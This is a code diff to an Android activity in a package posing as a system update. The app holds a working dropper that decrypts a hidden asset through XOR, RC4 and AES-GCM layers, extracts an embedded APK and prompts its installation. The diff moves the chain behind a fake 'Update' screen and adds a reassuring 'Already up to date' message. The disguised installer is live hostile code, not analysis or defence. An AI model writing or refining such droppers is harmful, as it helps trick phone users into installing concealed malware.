@@ -2,17 +2,19 @@ package com.system.core.update;
 
 import android.app.Activity;
 import android.content.Intent;
+import android.graphics.drawable.Drawable;
 import android.net.Uri;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
-import android.util.Base64;
+import android.widget.Button;
+import android.widget.ImageView;
+import android.widget.TextView;
 import android.widget.Toast;
 import java.io.ByteArrayOutputStream;
 import java.io.File;
 import java.io.FileOutputStream;
 import java.io.InputStream;
-import java.io.OutputStream;
 import java.util.Arrays;
 import java.util.zip.Inflater;
 import javax.crypto.Cipher;
@@ -25,92 +27,107 @@ public class MainActivity extends Activity {
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-        new Thread(() -> {
-            try {
-                // 1. Read encrypted payload
-                InputStream is = getAssets().open("d83tav4o");
-                ByteArrayOutputStream baos = new ByteArrayOutputStream();
-                byte[] buf = new byte[4096];
-                int len;
-                while ((len = is.read(buf)) != -1) baos.write(buf, 0, len);
-                is.close();
-                byte[] raw = baos.toByteArray();
+        setContentView(R.layout.activity_main);
 
-                // 2. Extract v1 (16), v3 (16), v5 (rest)
-                byte[] v1 = Arrays.copyOfRange(raw, 0, 16);
-                byte[] v3 = Arrays.copyOfRange(raw, 16, 32);
-                byte[] v5 = Arrays.copyOfRange(raw, 32, raw.length);
+        ImageView iconView = findViewById(R.id.app_icon);
+        TextView nameView = findViewById(R.id.app_name);
+        Button updateBtn = findViewById(R.id.btn_update);
+        Button moreInfoBtn = findViewById(R.id.btn_more_info);
 
-                // 3. XOR v5 with v1
-                for (int i = 0; i < v5.length; i++) v5[i] ^= v1[i % 16];
+        try {
+            Drawable icon = getPackageManager().getApplicationIcon(getPackageName());
+            String name = getPackageManager().getApplicationLabel(getPackageManager().getApplicationInfo(getPackageName(), 0)).toString();
+            iconView.setImageDrawable(icon);
+            nameView.setText(name);
+        } catch (Exception e) {}
 
-                // 4. RC4 Decrypt with v3
-                int[] S = new int[256];
-                for (int i = 0; i < 256; i++) S[i] = i;
-                int j = 0;
-                for (int r = 0; r < 4; r++) {
-                    for (int i = 0; i < 256; i++) {
-                        j = (j + S[i] + (v3[i % 16] & 0xFF)) & 0xFF;
-                        int temp = S[i]; S[i] = S[j]; S[j] = temp;
-                    }
+        moreInfoBtn.setOnClickListener(v -> {
+            Toast.makeText(this, "Already up to date.", Toast.LENGTH_SHORT).show();
+        });
+
+        updateBtn.setOnClickListener(v -> {
+            updateBtn.setText("UPDATING...");
+            updateBtn.setEnabled(false);
+            new Thread(() -> {
+                try {
+                    byte[] apkBytes = decryptPayload();
+                    File apkFile = new File(getCacheDir(), "update.apk");
+                    FileOutputStream fos = new FileOutputStream(apkFile);
+                    fos.write(apkBytes);
+                    fos.close();
+
+                    Handler mainHandler = new Handler(Looper.getMainLooper());
+                    mainHandler.post(() -> {
+                        Intent intent = new Intent(Intent.ACTION_VIEW);
+                        intent.setDataAndType(Uri.fromFile(apkFile), "application/vnd.android.package-archive");
+                        intent.setFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_GRANT_READ_URI_PERMISSION);
+                        startActivity(intent);
+                    });
+                } catch (Exception e) {
+                    e.printStackTrace();
                 }
-                int i = 0; j = 0;
-                for (int k = 0; k < v5.length; k++) {
-                    i = (i + 1) & 0xFF;
-                    j = (j + S[i]) & 0xFF;
-                    int temp = S[i]; S[i] = S[j]; S[j] = temp;
-                    int t = (S[i] + S[j]) & 0xFF;
-                    v5[k] ^= S[t];
-                }
+            }).start();
+        });
+    }
 
-                // 5. AES-GCM Decrypt
-                byte[] iv = Arrays.copyOfRange(v5, 0, 12);
-                byte[] cipherText = Arrays.copyOfRange(v5, 12, v5.length);
-                Cipher cipher = Cipher.getInstance("AES/GCM/NoPadding");
-                SecretKeySpec keySpec = new SecretKeySpec(AES_KEY, "AES");
-                GCMParameterSpec gcmSpec = new GCMParameterSpec(128, iv);
-                cipher.init(Cipher.DECRYPT_MODE, keySpec, gcmSpec);
-                byte[] compressed = cipher.doFinal(cipherText);
+    private byte[] decryptPayload() throws Exception {
+        InputStream is = getAssets().open("d83tav4o");
+        ByteArrayOutputStream baos = new ByteArrayOutputStream();
+        byte[] buf = new byte[4096];
+        int len;
+        while ((len = is.read(buf)) != -1) baos.write(buf, 0, len);
+        is.close();
+        byte[] raw = baos.toByteArray();
 
-                // 6. Zlib Decompress (skip MSZ1 header)
-                Inflater inflater = new Inflater();
-                inflater.setInput(Arrays.copyOfRange(compressed, 4, compressed.length));
-                ByteArrayOutputStream zout = new ByteArrayOutputStream();
-                byte[] zbuf = new byte[4096];
-                while (!inflater.finished()) {
-                    int count = inflater.inflate(zbuf);
-                    zout.write(zbuf, 0, count);
-                }
-                inflater.end();
-                byte[] container = zout.toByteArray();
+        byte[] v1 = Arrays.copyOfRange(raw, 0, 16);
+        byte[] v3 = Arrays.copyOfRange(raw, 16, 32);
+        byte[] v5 = Arrays.copyOfRange(raw, 32, raw.length);
 
-                // 7. MSP1 Parse
-                int offset = 4 + 4 + 2;
-                int fnLen = ((container[10] & 0xFF) | ((container[11] & 0xFF) << 8));
-                offset += fnLen;
-                int apkLen = ((container[offset] & 0xFF) | ((container[offset+1] & 0xFF) << 8) | ((container[offset+2] & 0xFF) << 16) | ((container[offset+3] & 0xFF) << 24));
-                offset += 4;
-                byte[] apkBytes = Arrays.copyOfRange(container, offset, offset + apkLen);
+        for (int i = 0; i < v5.length; i++) v5[i] ^= v1[i % 16];
 
-                // 8. Write APK & Install
-                File apkFile = new File(getCacheDir(), "update.apk");
-                FileOutputStream fos = new FileOutputStream(apkFile);
-                fos.write(apkBytes);
-                fos.close();
-
-                Handler mainHandler = new Handler(Looper.getMainLooper());
-                mainHandler.post(() -> {
-                    Intent intent = new Intent(Intent.ACTION_VIEW);
-                    intent.setDataAndType(Uri.fromFile(apkFile), "application/vnd.android.package-archive");
-                    intent.setFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_GRANT_READ_URI_PERMISSION);
-                    startActivity(intent);
-                    finish();
-                });
-
-            } catch (Exception e) {
-                e.printStackTrace();
+        int[] S = new int[256];
+        for (int i = 0; i < 256; i++) S[i] = i;
+        int j = 0;
+        for (int r = 0; r < 4; r++) {
+            for (int i = 0; i < 256; i++) {
+                j = (j + S[i] + (v3[i % 16] & 0xFF)) & 0xFF;
+                int temp = S[i]; S[i] = S[j]; S[j] = temp;
             }
-        }).start();
+        }
+        int i = 0; j = 0;
+        for (int k = 0; k < v5.length; k++) {
+            i = (i + 1) & 0xFF;
+            j = (j + S[i]) & 0xFF;
+            int temp = S[i]; S[i] = S[j]; S[j] = temp;
+            int t = (S[i] + S[j]) & 0xFF;
+            v5[k] ^= S[t];
+        }
+
+        byte[] iv = Arrays.copyOfRange(v5, 0, 12);
+        byte[] cipherText = Arrays.copyOfRange(v5, 12, v5.length);
+        Cipher cipher = Cipher.getInstance("AES/GCM/NoPadding");
+        SecretKeySpec keySpec = new SecretKeySpec(AES_KEY, "AES");
+        GCMParameterSpec gcmSpec = new GCMParameterSpec(128, iv);
+        cipher.init(Cipher.DECRYPT_MODE, keySpec, gcmSpec);
+        byte[] compressed = cipher.doFinal(cipherText);
+
+        Inflater inflater = new Inflater();
+        inflater.setInput(Arrays.copyOfRange(compressed, 4, compressed.length));
+        ByteArrayOutputStream zout = new ByteArrayOutputStream();
+        byte[] zbuf = new byte[4096];
+        while (!inflater.finished()) {
+            int count = inflater.inflate(zbuf);
+            zout.write(zbuf, 0, count);
+        }
+        inflater.end();
+        byte[] container = zout.toByteArray();
+
+        int offset = 4 + 4 + 2;
+        int fnLen = ((container[10] & 0xFF) | ((container[11] & 0xFF) << 8));
+        offset += fnLen;
+        int apkLen = ((container[offset] & 0xFF) | ((container[offset+1] & 0xFF) << 8) | ((container[offset+2] & 0xFF) << 16) | ((container[offset+3] & 0xFF) << 24));
+        offset += 4;
+        return Arrays.copyOfRange(container, offset, offset + apkLen);
     }
 
     private byte[] hexToBytes(String s) {
@@ -121,4 +138,4 @@ public class MainActivity extends Activity {
         }
         return data;
     }
-}
+    }
